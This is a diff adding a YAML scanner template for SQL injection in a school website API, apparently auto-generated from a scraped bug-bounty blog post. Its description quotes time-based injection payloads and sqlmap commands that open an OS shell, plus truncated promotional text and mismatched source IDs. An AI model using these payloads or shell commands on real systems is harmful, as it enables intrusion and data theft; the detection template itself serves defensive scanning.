@@ -1,0 +1,87 @@
+Id:
+VulnIde: 'vuln-Tss-19646'
+Name: 'SQL注入+RCE获取学校网站shell'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/api/v1/StudentSomething?parameter1=9999'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】SQL注入+RCE获取学校网站shell
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ESQL注入+RCE|获取学校网站shell%3C/h1%3E
+  %3Cp%3Esnoopy 迪哥讲事 2023-11-21 22:15%3C/p%3E
+  %3Ch1%3ESQL注入%3C/h1%3E
+  %3Cp%3E无意中发现一些数据是通过 API 获取的:(其实这种数据也很常见,就是其页面是一个XML文件)所以这里启动了 Burp，并在battering模式下通过intruder发送了以下SQL盲注有效负载。' or sleep(5)#--' or sleep(5)=';waitfor delay '0:0:5'--') or sleep(5)='结果：;waitfor delay '0:0:5'--这一条语句被执行。数据库延迟了5秒钟返回了数据包。请注意查看图片右下角的时间。（5193ms）下面是延迟10秒右下角时间戳（10114ms）后面使用sqlmap这个工具，利用该工具，能看到所有的数据库。数据库相当大，包含：用户名、密码、备份、地址、电话号码、电子邮件……远程代码执行(RCE)获取shell的方式很简单，这里使用sqlmap获取shell。sqlmap -u "https://xxx.com/api/v1/StudentSomething?parameter1=9999" -H "Cookie: uni-cookie=MY-COOKIE-HERE"  --random-agent --os-cmd whoamisqlmap响应返回了MSSQL的路径，且返回了我是DBA用户。（DBA：数据库管理员）之后，进行shell尝试。sqlmap -u "https://snoopy-college.tld/api/v1/StudentSomething?parameter1=9999" -H "Cookie: uni-cookie=MY-COOKIE-HERE"  --random-agent --os-shell如上所示，返回了shell。黑帽黑客可能会滥用此功能来：破坏网站关闭服务器/网站提取服务器上的所有文件（使用FTP服务器或其他）删除所有文件和目录如果你是一个长期主义者，欢迎加入我的知识星球(优先查看这个链接，里面可能还有优惠券)，我们一起往前走，每日都会更新，精细化运营，微信识别二维码付费即可加入，如不满意，72 小时内可在 App 内无条件自助退款往期回顾xss研究笔记SSRF研究笔记dom-xss精选文章2022年度精选文章Nuclei权威指南-如何躺赚漏洞赏金猎人系列-如何测试设置功能IV漏洞赏金猎人系列-如何测试注册功能以及相关Tips福利视频笔者自己录制的一套php视频教程(适合0基础的),感兴趣的童鞋可以看看,基础视频总共约200多集,目前已经录制完毕,后续还有更多视频出品https://space.bilibili.co
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-51113）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=151113
+  https://github.com/gelusus/wxvl
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: SQL注入+RCE获取学校网站shell
+    Description: |
+      【语料描述】SQL注入+RCE获取学校网站shell
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ESQL注入+RCE|获取学校网站shell%3C/h1%3E
+      %3Cp%3Esnoopy 迪哥讲事 2023-11-21 22:15%3C/p%3E
+      %3Ch1%3ESQL注入%3C/h1%3E
+      %3Cp%3E无意中发现一些数据是通过 API 获取的:(其实这种数据也很常见,就是其页面是一个XML文件)所以这里启动了 Burp，并在battering模式下通过intruder发送了以下SQL盲注有效负载。' or sleep(5)#--' or sleep(5)=';waitfor delay '0:0:5'--') or sleep(5)='结果：;waitfor delay '0:0:5'--这一条语句被执行。数据库延迟了5秒钟返回了数据包。请注意查看图片右下角的时间。（5193ms）下面是延迟10秒右下角时间戳（10114ms）后面使用sqlmap这个工具，利用该工具，能看到所有的数据库。数据库相当大，包含：用户名、密码、备份、地址、电话号码、电子邮件……远程代码执行(RCE)获取shell的方式很简单，这里使用sqlmap获取shell。sqlmap -u "https://xxx.com/api/v1/StudentSomething?parameter1=9999" -H "Cookie: uni-cookie=MY-COOKIE-HERE"  --random-agent --os-cmd whoamisqlmap响应返回了MSSQL的路径，且返回了我是DBA用户。（DBA：数据库管理员）之后，进行shell尝试。sqlmap -u "https://snoopy-college.tld/api/v1/StudentSomething?parameter1=9999" -H "Cookie: uni-cookie=MY-COOKIE-HERE"  --random-agent --os-shell如上所示，返回了shell。黑帽黑客可能会滥用此功能来：破坏网站关闭服务器/网站提取服务器上的所有文件（使用FTP服务器或其他）删除所有文件和目录如果你是一个长期主义者，欢迎加入我的知识星球(优先查看这个链接，里面可能还有优惠券)，我们一起往前走，每日都会更新，精细化运营，微信识别二维码付费即可加入，如不满意，72 小时内可在 App 内无条件自助退款往期回顾xss研究笔记SSRF研究笔记dom-xss精选文章2022年度精选文章Nuclei权威指南-如何躺赚漏洞赏金猎人系列-如何测试设置功能IV漏洞赏金猎人系列-如何测试注册功能以及相关Tips福利视频笔者自己录制的一套php视频教程(适合0基础的),感兴趣的童鞋可以看看,基础视频总共约200多集,目前已经录制完毕,后续还有更多视频出品https://space.bilibili.co
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-51113）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-51113)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-51113). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
